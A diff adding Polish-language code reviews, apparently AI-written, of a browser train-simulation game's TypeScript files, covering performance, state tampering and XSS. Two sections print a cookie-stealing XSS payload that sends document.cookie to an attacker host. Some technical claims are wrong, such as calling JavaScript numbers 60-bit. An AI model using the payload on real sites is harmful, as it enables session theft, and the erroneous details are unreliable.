@@ -1,0 +1,244 @@
+Ponieważ projekt działa w przeglądarce i opiera się na strukturze client-side (TypeScript/Phaser) z potencjalną warstwą komunikacji sieciowej, podchodzę do niego trzypoziomowo: od czystego kodu (Clean Code/Architektura), przez perspektywę analityka bezpieczeństwa (SOC/Detekcja), aż po mindset ofensywny (jak to złamać lub zmanipulować).
+1. Perspektywa Programisty (Architektura, Kod, Wydajność)
+
+Projekt napisany w TypeScript + Phaser to świetny wybór do symulacji gridowych i zarządzania obiektami w czasie rzeczywistym, ale niesie ze sobą typowe pułapki wydajnościowe i architektoniczne.
+
+    Zarządzanie Stanem i Pętla Gry (Game Loop):
+
+        Problem: W symulacjach transportowych (pociągi, automatyczny wzrost miast, kalkulacja ścieżek/pathfinding) łatwo wpaść w pułapkę zamrażania głównego wątku przeglądarki (tzw. long tasks > 50ms), co powoduje zacięcia (stuttering) w Phaserze.
+
+        Rekomendacja: Przenieś ciężkie obliczenia symulacyjne (np. algorytmy pathfinding jak A* dla pociągów, stany miast, logikę ekonomiczną) do Web Workers. Główny wątek powinien zajmować się wyłącznie renderowaniem grafiki i obsługą Webeventów.
+
+    Struktura Danych i Garbage Collection (GC):
+
+        Problem: Dynamiczne tworzenie obiektów (np. wagonów, ładunków, cząsteczek, eventów ruchowych) w pętli update() generuje ogromny nacisk na Garbage Collectera w JS/TS, co co jakiś czas powoduje mikrozacięcia.
+
+        Rekomendacja: Zastosuj wzorzec Object Pooling dla powtarzalnych elementów (pociągi, sygnały, efekty wizualne). Unikaj alokacji obiektów i tablic wewnątrz metod update().
+
+    Modularność (Separation of Concerns):
+
+        Problem: Często w grach hobbyści piszą monolit, gdzie logika Phaser Scene miesza się z matematyką siatki i logiką biznesową gry.
+
+        Rekomendacja: Trzymaj czysty podział na warstwy: Entities (dane czystego TS), Systems (czysta logika obliczeniowa) oraz Views/Scenes (Phaser, render, input).
+
+2. Perspektywa Bezpiecznika SOC (Monitoring, Integrity, Telemetria)
+
+Jeśli Iron-Hub ma posiadać komponent multiplayer lub chociażby zapisywanie stanu gry (save/load) na zewnętrznym serwerze, staje się celem dla manipulacji. Z punktu widzenia analityka SOC brakuje tu kilku warstw obrony i audytu:
+
+    Brak Walidacji Stanu po Stronie Serwera (Client-Side Authority):
+
+        Ryzyko: Jeśli gra jest czysto przeglądarkowa, a stan (pieniądze gracza, przepustowość linii, wybudowane tory) jest zarządzany wyłącznie w pamięci przeglądarki, gracz może go zmodyfikować w 5 sekund przez konsolę deweloperską.
+
+        Detekcja w SOC: W przypadku architektury sieciowej brak logów autorytatywnych (Server-Side Validation) uniemożliwia wykrycie anomalii (np. nagły przyrost waluty o 1000000% w logach transakcyjnych).
+
+    Zarządzanie Zależnościami (Supply Chain Security):
+
+        Ryzyko: Phaser i zewnętrzne biblioteki NPM mają swoje zależności. Podatności w pakietach zewnętrznych to najczęstsza brama wejścia w aplikacjach webowych.
+
+        Rekomendacja: Wdróż automatyczny skaning w CI/CD (np. npm audit, Dependabot lub Snyk) do wykrywania podatnych bibliotek (CVE).
+
+3. Perspektywa Hakera (Ofensywa & Threat Modeling)
+
+Patrzę na tę aplikację okiem kogoś, kto chce ją "rozmontować", oszukać ekonomię gry albo przejąć kontrolę nad sesją.
+
+    Vector 1: Console Injection & Memory Tampering (Przeglądarkowy Sandbox):
+
+        Jak to wygląda: Wchodzisz do gry, otwierasz DevTools (F12), a cały stan gry (np. player.money, trainsList, grid mapy) siedzi w globalnym obiekcie JS albo w menedżerze stanu dostępnym w oknie konsoli.
+
+        Eksploit: Wpisanie w konsoli np. window.gameManager.player.money += 999999 natychmiast daje Ci nieograniczone zasoby.
+
+        Jak to załatwić: Minimalizuj ekspozycję zmiennych globalnych w window. Budując aplikację w TypeScript, korzystaj z domknięć (closures) i modułów ES6, które naturalnie ukrywają zmienne prywatne przed bezpośrednim dostępem z konsoli (choć 100% ochrony na kliencie i tak nie osiągniesz bez serwera).
+
+    Vector 2: Manipulacja Stanem Zapisów (Local Storage / IndexedDB):
+
+        Jak to wygląda: Jeśli gra zapisuje postępy w localStorage lub IndexedDB w postaci czystego JSON-a, łatwo go wyeksportować, zmodyfikować liczbę punktów/pociągów i zaimportować z powrotem.
+
+        Jak to załatwić: Jeśli to konieczne, wprowadź prosty mechanizm haszowania (podpis cyfrowy HMAC) zapisywanego stanu za pomocą tajnego klucza (choć przy grach open-source klucz i tak można wyciągnąć z kodu JS) albo po prostu zaakceptuj, że w grach single-player offline gracz jest „panem swojego świata”. Jeśli pojawią się elementy sieciowe – wszystko musi liczyć się na backendzie.
+
+    Vector 3: XSS poprzez nazwy własne stacji / pociągów:
+
+        Jak to wygląda: Jeśli gra pozwala graczowi nazwać stację kolejową (np. Stacja Warszawa Centralna) i wyświetla tę nazwę bezpośrednio w DOM za pomocą innerHTML zamiast textContent / bezpiecznego data-bindingu w Phaserze/HTML, podatność na Cross-Site Scripting (XSS) gotowa. Wprowadzenie <script>fetch('[http://attacker.com/'+document.cookie](http://attacker.com/'+document.cookie))</script> jako nazwy pociągu mogłoby przejąć sesję innego gracza (gdyby istniał ranking online lub czat).
+
+        Jak to załatwić: Zawsze sanitizuj inputy tekstowe od użytkowników i unikaj wstrzykiwania surowego HTML-a.
+
+Podsumowanie i Rekomendacje (Checklista do wdrożenia):
+
+    Architektura: Wydziel logikę symulacji siatki i pociągów do osobnych modułów/klas niezależnych od biblioteki graficznej (ułatwi to testy jednostkowe i ewentualne przeniesienie logiki do Web Workera).
+
+    Bezpieczeństwo Client-Side: Pamiętaj zasadę: Never trust the client. Jeśli Iron-Hub ma doczekać się tabeli wyników (leaderboards) lub komponentu multiplayer, nie ufaj żadnym danym przesyłanym z przeglądarki – serwer musi weryfikować legalność każdego ruchu pociągu i każdej transakcji finansowej.
+
+    Sanityzacja: Zabezpiecz pola tekstowe (np. nazwy własne obiektów w grze) przed wstrzykiwaniem kodu (XSS).
+
+    Jakość kodu: Pilnuj struktur danych, żeby uniknąć wycieków pamięci i spadków FPS przy dużych mapach z setkami pociągów.
+	
+	
+	To jest świetny, bardzo czytelny punkt startowy aplikacji (prawdopodobnie główny plik wejściowy, np. main.ts lub index.ts). Widać tu pełną integrację silnika graficznego (Pixi.js), interfejsu (Preact ze store'em), warstwy zapisu stanu (localStorage / IndexedDB) oraz obsługi URL-i.
+
+Oto szybkie spojrzenie na ten kod z perspektywy programisty i hakera/bezpiecznika, a pod spodem propozycja, co możesz podrzucić dalej.
+Co myśleć o tym kodzie? (Mini-Code Review)
+
+    Plusy (Dobra robota!):
+
+        Bezpieczeństwo localStorage: Użycie bloków try...catch wokół localStorage.getItem / setItem to świetna praktyka. Zapobiega to całkowitemu wysypaniu się aplikacji (White Screen of Death), gdy użytkownik ma włączony tryb prywatny (Incognito) lub zablokowane ciasteczka/dane lokalne.
+
+        Smart Autosave: Sprawdzanie autosaveKey(game) !== autosavedKey przed zapisem oraz nasłuchiwanie na visibilitychange (zapis przy zamknięciu/zminimalizowaniu karty) to bardzo dojrzałe podejście – oszczędza zasoby i dysk, nie zapisując niczego, gdy gra stoi w spoczynku.
+
+        Integracja z konsolą deweloperską: Wystawienie window.game i obiektów debugujących pod import.meta.env.DEV jest super do testów, a jednocześnie bezpieczne, bo Vite automatycznie to wycina w buildzie produkcyjnym.
+
+    Drobne miejsca do poprawy / Ryzyka:
+
+        XSS przez parametry URL (URLSearchParams):
+        TypeScript
+
+        const seedParam = Number(params.get('seed'));
+        const sizeParam = Number(params.get('size'));
+
+        Tutaj rzutowanie na Number() w zasadzie neutralizuje bezpośredni XSS, ale jeśli w innych miejscach pobierasz stringi z location.search lub location.hash (np. nazwy firmy, wczytywanie niestandardowych ustawień) i wstrzykujesz je do DOM bez sanitizacji, stwarza to furtkę pod DOM-based XSS.
+
+        Zarządzanie stanem i wycieki pamięci:
+        TypeScript
+
+        game?.destroy();
+        game = new Game(app, state);
+
+        Upewnij się, że metoda .destroy() w klasie Game dokładnie czuści wszystkie listenery zdarzeń (np. okna przeglądarki, klawiatury, tickery Pixi.js), ponieważ przy częstym restartowaniu gry lub wczytywaniu nowych save'ów stary obiekt Game może zostać w pamięci (Memory Leak).
+		
+		
+		To jest serce modelu danych i stanu gry (state.ts). Kod jest bardzo czysty, elegancko typowany i od razu widać, że projekt powstaje z myślą o pełnej serializacji (zapis/odczyt) oraz determinizmie symulacji.Oto szybkie, konkretne code review tego pliku (z perspektywy programisty, SOC oraz hakera):1. Perspektywa Programisty (Architektura & Stan)Zalety:Jednoźródłowe źródło prawdy (Single Source of Truth): Cały stan gry (GameState) zamknięty w jednym interfejsie. To kluczowe, bo ułatwia implementację zapisu stanu (JSON.stringify), cofania ruchów czy synchronizacji sieciowej w przyszłości.Determinizm RNG: Użycie rng: { state: seed >>> 0 } (wymuszenie bezzygnatowej liczby całkowitej 32-bitowej za pomocą bitwise shift) to klasyczny, świetny trik do inicjalizacji generatora liczb pseudolosowych (np. LCg lub xorshift). Zapewnia to, że ten sam seed zawsze wygeneruje identyczny świat i zachowanie symulacji.Bezpieczeństwo nazw (Sanityzacja): Funkcja cleanCompanyName poprawnie obcina białe znaki (replace(/\s+/g, ' ')), limituje długość (COMPANY_NAME_MAX = 40) i dba o wartość domyślną.Potencjalne pułapki (Wydajność i Skalowanie):Rozmiar obiektów tablicowych w stanie: Pola takie jak stations, trains, signals, towns, industries, bridges, tunnels to płaskie tablice obiektów. Wraz z rozrostem mapy (np. 1024x1024) liczba obiektów w tablicach (szczególnie sygnałów i elementów torów) drastycznie rośnie. Przeszukiwanie takich tablic metodami .find() w głównej pętli gry (tick) może powodować drastyczne spadki FPS.Rekomendacja: Z czasem warto pomyśleć o indeksowaniu przestrzennym (np. prosty grid/hashmapa współrzędnych x,y do szybkiego wyszukiwania obiektów na mapie w czasie $O(1)$ zamiast przeszukiwania całej tablicy w czasie $O(N)$).2. Perspektywa Bezpieczeństwa i Hakera (Manipulacja Stanem & Zapisy)Wektor: Modyfikacja plików zapisu (Save File Tampering):Ponieważ cały GameState trafia do pliku zapisu (lub localStorage), gracz może łatwo wyeksportować save do JSON-a, otworzyć go w edytorze tekstowym, zmienić pole money: 10000 na money: 999999999 i zaimportować z powrotem.Werdykt: Dla gry typu single-player offline to całkowicie normalne i akceptowalne (w stylu OpenTTD czy SimCity – cheatowanie przez pliki save to wręcz część nostalgicznej zabawy). Jeśli jednak w przyszłości planujesz rankingi online (Leaderboards), ten stan nie może być autorytatywny na kliencie.Wektor: XSS w nazwie firmy (companyName):cleanCompanyName ładnie przycina stringa, ale czy ta nazwa jest potem bezpiecznie renderowana w interfejsie (Preact / DOM)?Jeśli nazwa firmy zostanie wyświetlona w jakimś miejscu przy użyciu surowego HTML-a (np. dangerouslySetInnerHTML), gracz wpisujący jako nazwę firmy <script>fetch('http://attacker/?cookie='+document.cookie)</script> doprowadziłby do wykonania kodu w przeglądarce.Rekomendacja: Upewnij się, że w komponentach UI nazwa firmy jest zawsze renderowana jako czysty tekst (w Preact/JSX dzieje się to domyślnie, chyba że używa się specjalnych furtek).
+		
+		
+		
+		Oto kompleksowy przegląd pliku train.ts, który odpowiada za cały model biznesowy, zarządzanie, stany oraz operacje komend na pociągach w Iron-Hub.
+
+Oto ocena tego kodu z perspektywy architekta oprogramowania, inżyniera bezpieczeństwa oraz hakera.
+1. Perspektywa Programisty (Czysty Kod, Architektura & TypeScript)
+
+    Zalety:
+
+        Silne i czyste typowanie: Interfejsy Train, Step oraz WagonLoad są wzorowo zdefiniowane. Użycie unii literałowych (TrainStatus = 'depot' | 'running' | 'loading') zapewnia bezpieczeństwo typów w całym silniku.
+
+        Czyste funkcje (Pure Functions / Business Logic): Logika planowania zakupu (planBuyTrain) jest całkowicie oddzielona od samej modyfikacji stanu (buyTrain). Pozwala to na łatwe testowanie i symulowanie akcji UI przed ich faktycznym wykonaniem na stanie gry.
+
+        Zaawansowane mechaniki zarządzania flotą: Implementacja współdzielonych rozkładów (shareId, sharedTrains, unshare) oraz systemów odstępów (spacing, lineHeadway) pokazuje bardzo dojrzałe podejście do symulatorów transportowych (w stylu OpenTTD).
+
+    Miejsca do optymalizacji:
+
+        Złożoność operacji na tablicach (filter, find): W funkcji dropStationFromOrders oraz occupiedTiles iterujesz po wszystkich pociągach i ich elementach (trail, reservedAhead). Przy tysiącach pociągów na gigantycznej mapie (np. 1024x1024) operacje te w każdej klatce lub przy usuwaniu stacji mogą powodować chwilowe zacięcia.
+
+        Rekomendacja: Jeśli liczba pociągów mocno wzrośnie, warto prowadzić indeksowanie odwrócone (np. słownik mapujący ID stacji na listę pociągów, które mają ją w rozkładzie), zamiast przeszukiwać całą kolekcję pociągów pętlami filter().
+
+2. Perspektywa Bezpiecznika SOC (Logika Biznesowa & Walidacja Stanu)
+
+    Zalety:
+
+        Ścisła walidacja komend: Funkcje takie jak buyTrain, setOrders czy requestReplace dokładnie sprawdzają warunki brzegowe (czy pociąg istnieje, czy stacja jest poprawna, czy gracza stać na zakup cost > state.money). Zabezpiecza to przed korupcją stanu gry poprzez niepoprawne dane z UI.
+
+        Bezpieczna obsługa brakujących referencji: Funkcje pomocnicze bezpiecznie radzą sobie z sytuacjami, gdy np. stacja zostanie usunięta (dropStationFromOrders).
+
+3. Perspektywa Hakera (Ofensywa & Manipulacja Gospodarką Gry)
+
+    Wektor: Arbitralna manipulacja stanem ekonomicznym przez konsolę / save:
+
+        Zauważ, że komendy takie jak buyTrain, sellTrain, setOrders operują na przekazanym obiekcie GameState. Jeśli w grze single-player gracz otworzy konsolę deweloperską (window.ironhub.game.state), może wprost wykonać np.:
+        TypeScript
+
+        window.ironhub.game.state.money += 1000000;
+        // lub stworzyć pociąg z darmowym silnikiem
+
+        Werdykt: Ponieważ architektura jest czysto Client-Side (wszystko dzieje się w przeglądarce), jest to całkowicie naturalne dla gier offline. Jeśli jednak kiedykolwiek powrze pomysł zrobienia z Iron-Hub gry multiplayer z centralnym serwerem, żaden z tych helperów nie może ufać danym przesłanym z klienta (np. żądaniu zakupu pociągu z parametrami wysłanymi przez użytkownika) – serwer musiałby weryfikować stan konta i uprawnienia niezależnie.
+
+Podsumowanie
+
+Kod w train.ts stoi na bardzo wysokim poziomie technicznym. Jest czytelny, wysoce modularny i świetnie oddaje skomplikowaną logikę kolei (wspólne linie, wymiany lokomotyw, zarządzanie rezerwacjami tras).
+
+
+Plik steps.ts to podstawa silnika routingu i poruszania się pociągów po siatce świata (w tym tunele, mosty, metro i zajezdnie). Kod ten ma kluczowe znaczenie dla wydajności gry, ponieważ algorytmy wyszukiwania ścieżek (np. A*) odpytują funkcję successors setki lub tysiące razy na sekundę.Oto code review tego pliku z trzech perspektyw:1. Perspektywa Programisty (Wydajność, Algorytmy & Architektura)Zalety (Świetna robota!):Wydajne klucze grafu (stepKey): Zamiast kosztownych alokacji ciągów tekstowych (np. "${s.x},${s.y},${s.track}") jako kluczy w słownikach/zbiorach A*, używasz unikalnego kodowania liczbowego: ((s.y * mapWidth + s.x) * 17 + TRACK_INDEX[s.track]!) * 5 + (s.entry + 1). To ogromny zysk wydajnościowy w JavaScript/TypeScript przy algorytmach pathfinding, eliminujący presję na Garbage Collectora.Kompleksowa obsługa wielopoziomowości: Logika elegancko radzi sobie z przejściami między powierzchnią, mostami, tunelami i metrem (poziom -1), uwzględniając kierunki wjazdów, rampy (rampDown) i przyczółki.Determinizm: Kolejność zwracanych sukcesorów (successors) jest w pełni deterministyczna, co jest kluczowe dla stabilności symulacji.Drobne uwagi / optymalizacje:Wyszukiwanie zajezdni: W funkcji successors znajduje się linijka:TypeScriptconst depotId = map.depot[y * map.width + x];
+if (depotId && state.depots.find((d) => d.id === depotId)?.side === entry)
+Metoda .find() przeszukuje tablicę state.depots dla każdego kafelka podczas ekspansji grafu. Jeśli miast/zajezdni jest dużo, może to generować narzut. Warto rozważyć zmapowanie ID zajezdni do obiektu zajezdni w słowniku Map podczas inicjalizacji poziomu, aby wyszukiwać je w czasie $O(1)$.2. Perspektywa Bezpiecznika SOC (Odporność na Anomalie & Stan)Zalety:Bezpieczeństwo granic mapy: Obecność warunku if (!inBounds(map, x, y)) return []; zapobiega wyjściu poza zakres tablic (Buffer Overflow / IndexError), co ucięło by działanie skryptu lub powodowało awarię renderera.Bezpieczne mapowania bitowe: Użycie statycznych słowników z rzutowaniem indeksów chroni przed niespodziewanymi wartościami undefined w trakcie sprawdzania bitów torów.3. Perspektywa Hakera (Manipulacja Grafem & Malicious States)Wektor: Crafted Save Files / Memory Corruption w Pathfinding (DoS):Jak to działa: Jeśli gracz zmodyfikuje plik zapisu (lub strukturę GameState w konsoli) tak, aby stworzyć zapętlony tunel, błędny bit mostu lub cykliczne referencje w mapie wysokości/torów, algorytm A* korzystający z successors może wpaść w nieskończoną pętlę (Infinite Loop) albo wygenerować gigantyczny drzewiasty graf, który zamrozi wątek przeglądarki (Tab Unresponsive / Client-side Denial of Service).Jak zabezpieczyć: W silnikach gier odpornych na manipulacje save'ami wprowadza się limity głębokości (max depth) lub liczby iteracji (max iterations) dla algorytmów pathfinding. Ponieważ jednak to gra typu single-player, ewentualne zapętlenie i zamrożenie przeglądarki uderza wyłącznie w samego cheatera.PodsumowanieKod w steps.ts jest napisaną bardzo wydajnie i z głową implementacją logiki grafowej dla symulatora transportowego. Matematyczne generowanie kluczy kroków (stepKey) zasługuje na osobną pochwałę za znajomość optymalizacji w JS/TS.
+
+
+Plik town.ts odpowiada za logikę miast: zarządzanie budową domów, populacją, metrem, sprawdzaniem kafelków oraz proceduralnym generowaniem klimatycznych, polskich nazw miast (wraz z osobnym, deterministycznym generatorem losowym).Oto szczegółowy code review z perspektywy programisty, analityka SOC oraz hakera.1. Perspektywa Programisty (Architektura, Wydajność & Jakość Kodu)Zalety (Wzorcowa robota!):Izolacja strumienia losowości (PRNG Isolation): W funkcji townNameGenerator zastosowano dedykowany generator losowy z osobnym seedem (seed ^ 0x51ed270b). To kapitalna praktyka w generowaniu proceduralnym – dzięki temu losowanie nazw miast nie wpływa na globalny stan PRNG całej symulacji gry. Świat zachowuje pełny determinizm nawet przy zmianach w generatorze nazw.Ochrona przed nieskończoną pętlą (Safe Fallback): Pętla generowania unikalnych nazw ma sztywny limit prób (attempt < 100) oraz elegancki mechanizm zapasowy (Osiedle ${++fallback}). Zapobiega to zamrożeniu wątku głównego (hang/freeze), gdy pula kombinacji nazewniczych zacznie się wyczerpywać.Optymalizacja przestrzenna: Funkcja townTiles ogranicza przeszukiwanie mapy do lokalnego prostokąta (TOWN_EXTENT = 16), zamiast iterować po całej macierzy świata. Dla dużych map (np. 1024x1024) to kluczowe dla zachowania wysokiej płynności (FPS).Drobne uwagi / optymalizacje:townTiles przeszukuje wycinek o wymiarach ok. $33 \times 33$ kafelków za każdym razem, gdy wywoływana jest funkcja townPopulation lub townHouseCount. Jeśli te funkcje są wywoływane w każdej klatce (tick) dla każdego miasta, może to generować niepotrzebnynarzut procesora. Warto rozważyć cachowanie liczby mieszkańców w obiekcie Town i aktualizowanie jej tylko wtedy, gdy faktycznie zmieni się stan kafelka domu.2. Perspektywa Bezpiecznika SOC (Bezpieczeństwo i Odporność na Błędy)Zalety:Bezpieczne zapytania o granice: Funkcja townAt korzysta z inBounds(state.map, x, y), co uniemożliwia błędy typu Index Out of Bounds przy odpytaniu o współrzędne spoza planszy.Odporność na brak danych: Użycie bezpiecznego optional chaining i operatorów logicznych (np. id ? state.towns.find(...) : undefined) zapobiega awariom typu TypeError: Cannot read properties of undefined przy uszkodzonych lub niepełnych stanach mapy.3. Perspektywa Hakera (Threat Modeling & Edge Cases)Wektor: Kolizje nazw / Exhaustion Attack (DoS):Jak to wygląda: Teoretycznie, przy ekstremalnie wielkich mapach z tysiącami miast, pula losowych kombinacji rdzeni i końcówek mogłaby się wyczerpać, zmuszając algorytm do wykonania 100 iteracji dla każdego nowego miasta.Jak to obsłużono: Zastosowanie mechanizmu fallback (Osiedle ${++fallback}) całkowicie neutralizuje ten atak, gwarantując, że generator nigdy nie wpadnie w nieskończoną pętlę.Wektor: XSS w nazwach miast:Jeśli gra pozwala graczowi na późniejszą zmianę nazwy miasta (np. w oknie UI), a ta nazwa trafia do DOM bez wcześniejszej sanitizycji (np. jako innerHTML), pojawia się ryzyko Cross-Site Scripting. Proceduralnie generowane nazwy z tablic są całkowicie bezpieczne.PodsumowanieKod w pliku town.ts jest napisany bardzo dojrzałe. Użycie dedykowanego seeda do nazw miast oraz zabezpieczenie pętli losowania dowodzi świetnego kunsztu inżynieryjnego.
+
+
+Plik finance.ts odpowiada za cały system ekonomiczny gry: budżet miesięczny, rejestr wydatków i przychodów (ledger), historię finansową, kredyty oraz mechanizm bankructwa.
+
+Oto krótkie i konkretne code review tego modułu z przyjętych przez nas trzech perspektyw:
+1. Perspektywa Programisty (Czysty Kod & Pułapki Numeryczne)
+
+    Zalety (Bardzo dobra robota!):
+
+        Krótko i na temat: Moduł jest minimalistyczny, funkcyjny i ma jasny podział odpowiedzialności. Operacje spend i earn elegancko aktualizują zarówno saldo gotówkowe, jak i bieżący rejestr wydatków (kategorii).
+
+        Zarządzanie historią: Ograniczenie historii do 12 miesięcy za pomocą if (f.history.length > LEDGER_HISTORY) f.history.shift(); to klasyczny, prosty i skuteczny mechanizm przesuwanego okna (sliding window).
+
+        Sprytna obsługa zwrotów: Ujemna kwota w spend (np. przy sprzedaży pociągu) automatycznie pomniejsza odpowiednią kategorię kosztów i zwiększa gotówkę (state.money -= (-amount) staje się dodawaniem).
+
+    Potencjalna pułapka (Floating-Point Precision):
+
+        Problem: W JavaScript/TypeScript wszystkie liczby to 60-bitowe zmiennoprzecinkowe (IEEE 754). Jeśli obliczenia finansowe (np. odsetki Math.round((state.finances.loan * LOAN_INTEREST) / 12)) operują na wartościach zmiennoprzecinkowych, po pewnym czasie w grze mogą pojawić się błędy zaokrągleń typu 100.00000000000003 zł albo dziwne ułamki groszy w saldzie.
+
+        Rekomendacja: W grach ekonomicznych najlepiej przechowywać pieniądze jako całkowite najmniejsze jednostki waluty (np. grosze / centy jako number całkowity) i dopiero przy renderowaniu w UI dzielić przez 100, żeby wyświetlić złotówki. Warto upewnić się, że state.money i wartości w ECONOMY operują na czystych integerach.
+
+2. Perspektywa Bezpiecznika SOC (Spójność Stanu & Walidacja)
+
+    Zalety:
+
+        Przewidywalna ścieżka krytyczna: Mechanizm checkDebt ma jasną logikę odliczania miesięcy zadłużenia (BANKRUPTCY_MONTHS - f.debtMonths), co uniemożliwia nagłe, niespójne stany gry – bankructwo jest deterministyczne.
+
+    Kwestia walidacji biznesowej:
+
+        Funkcja spend bezwzględnie odejmuje kwotę od state.money, nawet jeśli saldo spadnie poniżej zera (co zresztą jest celowe, bo gra dopuszcza dług do momentu bankructwa). Logika weryfikacji, czy gracza na coś stać, musi być przeprowadzana przed wywołaniem spend (co zresztą widzieliśmy wcześniej np. w planBuyTrain). To dobra praktyka rozdzielenia fazy planowania od wykonania.
+
+3. Perspektywa Hakera (Manipulacja Ekonomią)
+
+    Wektor: Ujemne kwoty i integer overflow:
+
+        Jak to działa: Ponieważ spend przyjmuje dowolny amount, przekazanie tam wartości ujemnej de facto zwiększa stan konta gracza (zwrot). Gdyby interfejs lub jakaś podatna komenda pozwalała użytkownikowi zmanipulować parametr amount (np. podanie -999999999 jako koszt zakupu toru), gracz mógłby wygenerować nieskończoną gotówkę.
+
+        Zabezpieczenie: W środowisku zaufanym (klient gry) to tylko zabawa, ale w architekturze sieciowej funkcja modyfikująca finanse musiałaby być rygorystycznie zabezpieczona przed przekazaniem ujemnych kosztów w miejscach przeznaczonych na wydatki.
+
+Podsumowanie
+
+Kod w finance.ts jest czysty, elegancki i bezbłędnie realizuje założoną mechanikę finansową symulatora.
+
+
+
+Oto code review pliku gfx.ts, który odpowiada za zarządzanie grafiką, ładowanie atlasów z OpenTTD / OpenGFX, obsługę pikselartowego skalowania oraz renderowanie klatek w Pixi.js.
+
+Oto spojrzenie na ten kod z perspektywy programisty, inżyniera SOC i hakera:
+1. Perspektywa Programisty (Grafika, Wydajność & Architektura)
+
+    Zalety (Kapitalna robota!):
+
+        Prawidłowe skalowanie pikseli (scaleMode = 'nearest'): To absolutny "święty Graal" przy retro grach w stylu OpenTTD. Ustawienie page.source.scaleMode = 'nearest' zapobiega rozmyciu tekstur (bilinear filtering) podczas przybliżania i oddalania mapy, dzięki czemu grafika zachowuje ostry, pixel-artowy charakter.
+
+        Elegancki Fallback (Odporność na brak zasobów): Blok try...catch w loadGfx sprawia, że jeśli pliki z grafiką nie wczytają się (np. błąd sieci, brak folderu gfx), gra nie wyrzuca błędu krytycznego, tylko grzecznie zwraca false i przełącza się na proste kształty wektorowe.
+
+        Sprytne mapowanie UI (spriteStyle): Generowanie stylów CSS do wyświetlania wycinków atlasu jako tła elementów HTML (np. okien interfejsu Preact) bezpośrednio ze współrzędnych klatki to bardzo zgrabny most łączący silnik Pixi.js z DOM.
+
+    Mniejsze uwagi / dobre praktyki:
+
+        Globalny stan modułu (let data: GfxData | null = null; const frames = new Map();) jest standardem dla menedżerów zasobów w grach przeglądarkowych, ale warto upewnić się, że w przypadku hot-reloadingu (np. podczas prac w trybie deweloperskim z Vite) stan ten nie duplikuje się lub poprawnie nadpisuje przy ponownym załadowaniu modułu.
+
+2. Perspektywa Bezpiecznika SOC (Supply Chain & Inwentaryzacja)
+
+    Zalety / Obserwacje:
+
+        Zależności zewnętrzne i licencje: W komentarzu słusznie zauważono kwestię GPL v2 dla zasobów OpenGFX (używane tylko na czas testów). Z punktu widzenia audytu kodu i polityki Open Source, jasne oznaczanie pochodzenia assetów jest kluczowe, aby przypadkowo nie wrzucić kodu/zasobów o restrykcyjnej licencji do produkcyjnego buildu komercyjnego.
+
+        Bezpieczne parsowanie: Pobieranie JSON-a i rzutowanie as GfxData zakłada, że plik manifestu ma poprawną strukturę. W środowiskach produkcyjnych warto dopisać prostą walidację schematu (np. za pomocą Zod), zwłaszcza jeśli pliki gfx.json byłyby generowane automatycznie przez zewnętrzne skrypty pythona (build_atlas.py).
+
+3. Perspektywa Hakera (Asset Tampering & Injection Vectors)
+
+    Wektor: Malicious Asset Substitution (Podmiana zasobów):
+
+        Jak to działa: Gra pobiera gfx.json oraz strony tekstur dynamicznie za pomocą fetch(${base}gfx.json) oraz Assets.load. Jeśli aplikacja serwuje te pliki z niezabezpieczonego serwera HTTP (lub CDN podatnego na man-in-the-middle / DNS spoofing), atakujący może podmienić plik gfx.json lub tekstury PNG na zmodyfikowane wersje.
+
+        Efekt: Podmiana JSON-a z ujemnymi lub gigantycznymi wymiarami klatek (w, h, ox, oy) mogłaby wywołać błędy alokacji pamięci w Pixi.js, zakłócić renderowanie, doprowadzić do awarii przeglądarki (Client-side DoS), lub – w skrajnych scenariuszach z podatnościami w parserach graficznych biblioteki – wywołać niepoprawne zachowanie buforów.
+
+        Zabezpieczenie: W środowiskach webowych produkcyjnych stosuje się mechanizmy Subresource Integrity (SRI) lub podpisywanie kryptograficzne manifestów zasobów.
+
+Podsumowanie
+
+Kod w pliku gfx.ts jest czysty, napisany z dużą świadomością specyfiki silnika Pixi.js oraz technicznych wymagań stawianych grom retro (jak nearest filtering i mapowanie kierunków TTD ttdDirection).
+
